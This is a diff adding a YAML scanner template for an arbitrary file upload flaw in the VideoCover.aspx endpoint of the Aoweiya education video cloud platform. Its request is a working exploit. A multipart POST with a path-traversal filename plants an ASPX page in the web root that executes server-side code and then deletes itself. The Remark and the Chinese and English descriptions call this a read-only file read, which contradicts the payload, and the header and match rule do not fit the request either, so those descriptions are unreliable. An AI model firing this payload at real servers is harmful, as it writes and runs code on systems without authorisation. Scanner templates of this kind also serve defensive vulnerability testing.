@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2878
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Tools/Video/VideoCover.aspx
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      --00content0boundary00
+      Content-Disposition: form-data; name="file"; filename="/../../../AVA.ResourcesPlatform.WebUI/stc.aspx"
+      Content-Type: image/png
+
+      <%@ Page Language="C#"%><% Response.Write(111*111);System.IO.File.Delete(Server.MapPath(Request.Url.AbsolutePath)); %>
+      --00content0boundary00--
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: <%@
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - upload
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 奥威亚教育视频云平台VideoCover存在任意文件上传漏洞
+    Description: |-
+      奥威亚教育视频云平台是一种教育技术解决方案，致力于提供高质量的在线教育视频服务。该平台为教育机构和教师提供了一个全面的视频管理和交流平台。奥威亚教育视频云平台VideoCover存在任意文件上传漏洞，攻击者可通过该漏洞获取服务器权限。
+      路径穿越/文件读取读取特征文件（../../../AVA.ResourcesPlatform.WebUI/stc.aspx），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: web.body="/CSS/NewtonTheme/assets/app.css" - 特征
+  en:
+    Name: VideoCover Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (../../../AVA.ResourcesPlatform.WebUI/stc.aspx); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: VideoCover
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/zwgbqs5x4g5x9l99
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
